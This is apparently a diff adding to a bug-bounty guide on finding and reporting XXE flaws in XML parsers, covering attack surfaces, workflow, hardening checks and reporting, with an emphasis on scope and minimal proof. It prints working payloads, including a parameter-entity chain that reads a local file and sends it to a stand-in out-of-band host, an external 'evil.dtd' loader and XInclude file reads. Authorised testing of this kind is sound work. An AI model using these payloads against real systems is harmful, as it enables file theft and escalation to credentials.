@@ -35,3 +35,101 @@ XXE → file read → secrets → infrastructure access → Critical
 XXE → SSRF → cloud metadata → RCE → Critical
 XXE → billion laughs DoS → High
 ```
+
+## PARSER INVENTORY — FIND EVERY XML SURFACE
+
+XXE hides wherever XML is parsed, and most targets parse it in more places than the obvious `/api/xml`:
+
+- **Uploads:** SVG images, DOCX/XLSX/PPTX (OOXML is zipped XML — `word/document.xml`, `xl/workbook.xml`), EPUB, ODF, KML/GPX route imports, RSS/OPML feed import, avatar SVG.
+- **Protocols:** SOAP endpoints (including "legacy" ones behind REST front ends), XML-RPC (`/xmlrpc.php`, `/RPC2`), SAML SSO responses/assertions, WebDAV bodies, XMPP stanzas.
+- **APIs in disguise:** endpoints that accept JSON but also honour `Content-Type: application/xml` or `text/xml` — replay a JSON request as equivalent XML before concluding "no XML here." Old parsers also wake up on `application/*+xml`.
+- **Pipelines:** invoice/order imports (UBL, cXML), config-file upload, plist files, Android manifest/resManifest processing, CI config parsers, log ingestion that parses XML events.
+- **Second-order:** the XML is stored and parsed later by a different, weaker parser (reporting engine, thumbnail renderer, search indexer). A payload that does nothing on upload may fire in the back office.
+
+For each surface, note the parser if you can fingerprint it (error messages name Xerces, libxml2, Woodstox, .NET `XmlReader`, Python `lxml`/`xml.etree`, PHP `simplexml`): payload syntax and hardening behaviour differ per parser, and the report is stronger for naming it.
+
+## WORKFLOW
+
+1. **Baseline first:** submit a well-formed document with a harmless *internal* entity (`<!ENTITY t "TESTMARKER">`) and confirm it expands. Entity expansion working = DTD processing is on; no expansion and no error = likely hardened or DTDs ignored — move on quickly.
+2. **External probe:** swap in an external entity pointing at your OOB listener with a unique token per surface. A DNS/HTTP callback proves external resolution even when nothing reflects.
+3. **Classify:** reflected (file content in response), stored, error-based, or blind-OOB only. This decides the extraction channel below.
+4. **Extract minimally:** one small, non-sensitive file or a single line as proof (`/etc/hostname`, first line of `/etc/passwd`). Full credential files are rarely needed and often against policy.
+5. **Test the sibling surfaces** with the working payload shape — the same parser config usually repeats across the upload, SOAP, and import paths.
+
+## PARAMETER ENTITIES AND BLIND EXFILTRATION
+
+When general entities are blocked or nothing reflects, parameter entities (`%`) are the workhorse — they are evaluated inside the DTD, before most filters look:
+
+```xml
+<?xml version="1.0"?>
+<!DOCTYPE r [
+  <!ENTITY % file SYSTEM "file:///etc/hostname">
+  <!ENTITY % eval "<!ENTITY &#x25; exfil SYSTEM 'http://OOB/?d=%file;'>">
+  % eval;
+]>
+<r>&exfil;</r>
+```
+
+- **External DTD is the reliable form:** many parsers refuse to define entities inside entities in the *internal* subset but happily do it from an external DTD you host:
+  ```xml
+  <!DOCTYPE r [<!ENTITY % dtd SYSTEM "http://OOB/evil.dtd"> % dtd;]>
+  ```
+  with `evil.dtd` carrying the `% file` / `% eval` / `% exfil` chain above.
+- **Exfil channel limits:** file content goes out in a URL — newlines and special characters break it. Single-line files work raw; multi-line content needs the parser to error or a filter-friendly file. Expect to extract `/etc/hostname`, a config value, or one line — plan the proof around that.
+- **Local-DTD trick (no outbound needed for the DTD itself):** many systems ship reusable DTDs on disk (Java, DocBook, `/usr/share/xml/...`). Redefining a parameter entity from a local DTD lets you build the exfil chain even when the internal subset is restricted — worth trying when external DTD fetch is blocked but OOB HTTP from entities works.
+
+## ERROR-BASED EXTRACTION
+
+If the parser returns verbose errors, skip OOB exfil entirely:
+
+- Point the entity at a nonexistent path built from the file content — e.g. `file:///nonexistent/%file;` style constructions via parameter entities — and the "file not found" error echoes the content back in the response.
+- Fingerprint first: Xerces and libxml2 leak paths/content in errors; .NET and hardened parsers return generic messages (then OOB is your only channel).
+- Also probe **XInclude** (`<xi:include parse="text" href="file:///etc/hostname"/>`) and **XML Schema imports** (`xsi:schemaLocation`) — separate code paths, sometimes left enabled when DTDs are disabled, and frequently missed by "XXE fixed" patches that only set one parser flag.
+
+## SVG, DOCX, AND SAML — SURFACE NOTES
+
+- **SVG:** upload as an avatar/image; the entity fires when the image is *rendered or thumbnailed*, often server-side by ImageMagick/rsvg/Batik — check the rendered output and OOB, not the upload response. SVG also carries `<image href>` and CSS `@import` as non-DTD SSRF vectors if entities are dead.
+- **DOCX/XLSX:** unzip a valid file, inject the DOCTYPE into `word/document.xml` (or `[Content_Types].xml` in some parsers), rezip preserving structure. The parser that matters may be the preview/conversion service, not the upload handler.
+- **SAML:** an XXE in the assertion parser is pre-auth by design — high value, but test only on programs that list SSO in scope, and prove with OOB/file-read on the IdP-facing endpoint, never by tampering with a real login assertion beyond the agreed test account.
+
+## BILLION LAUGHS — CAUTION AND POLICY
+
+Entity-expansion DoS (billion laughs / quadratic blowup) is real but is the **weakest and riskiest** XXE demonstration:
+
+- Many programs classify pure DoS as low/informational or explicitly out of scope — check policy *before* testing; never run an unbounded expansion against production.
+- If you test at all, use a tiny bounded expansion (a few KB → a few hundred KB), measure response time/memory behaviour once, and stop. You are proving the parser expands entities recursively, which the file-read/OOB payload already proves more safely.
+- Report expansion DoS as a hardening note attached to the real XXE finding, not as the headline.
+
+## PARSER HARDENING CHECKS (WHAT "FIXED" LOOKS LIKE)
+
+Useful for verification and retest reports — a parser is only hardened when *all* of these hold:
+
+- DOCTYPE declarations rejected or DTD processing disabled (`disallow-doctype-decl` / `XMLConstants.FEATURE_SECURE_PROCESSING` with external access restricted in Java; `resolve_entities=False` / defusedxml in Python; `LIBXML_NONET` + no `LIBXML_NOENT` in libxml2; `DtdProcessing.Prohibit` or `XmlResolver = null` in .NET).
+- External general entities **and** parameter entities both inert (test both — partial fixes that block `<!ENTITY xxe SYSTEM ...>` but leave `%` external DTD loading are common).
+- XInclude and schema-location fetching disabled, not just DTDs.
+- Upload pipelines (SVG/OOXML) parse with the same hardened settings as the API — retest every surface from the inventory, not just the one you reported.
+
+## FALSE-POSITIVE TRAPS
+
+- **Callback from a scanner or the CMS itself:** feed/preview features fetch remote DTDs for legitimate reasons; correlate your unique token and timing before claiming.
+- **Entity defined but never resolved:** some parsers accept the DOCTYPE, expand internal entities, and silently drop external ones — expansion of `&xxe;` to empty is *not* file read. Require content or OOB proof.
+- **WAF-shaped success:** a 200 with your payload reflected in an error page is the WAF echoing input, not the parser processing it.
+- **`/etc/passwd` blocked ≠ not vulnerable:** content filters on the response may strip known file bodies while other files (`/etc/hostname`, app config) read fine — try a neutral file before downgrading.
+
+## ESCALATION PATHS
+
+- File read → app config/source → DB creds or signing keys → authenticated compromise (state each hop you actually proved).
+- XXE-SSRF → cloud metadata (see `hunt-ssrf-advanced`) → instance credentials.
+- Pre-auth SAML/SOAP XXE → internal file read on the identity-facing service — severity rides on the surface, not just the payload.
+- Blind OOB only → error-based channel → targeted one-line extraction; if no channel exists, report as blind XXE with the callback evidence and let impact be argued from parser position.
+
+## REPORTING CHECKLIST
+
+- [ ] Exact surface (endpoint/upload/protocol) and parser fingerprint, if known
+- [ ] Baseline proof DTD processing is enabled (internal entity expansion)
+- [ ] Working payload verbatim, with the channel used: reflected / error-based / blind OOB
+- [ ] Minimal extraction proof (one line / hostname) — no bulk file dumps
+- [ ] For blind: OOB logs with unique token, timestamps, source IP correlated to the request
+- [ ] Sibling surfaces tested with the same payload shape, results listed
+- [ ] DoS, if mentioned at all, bounded and policy-checked — never the headline
+- [ ] Retest criteria: all four hardening checks above, per surface
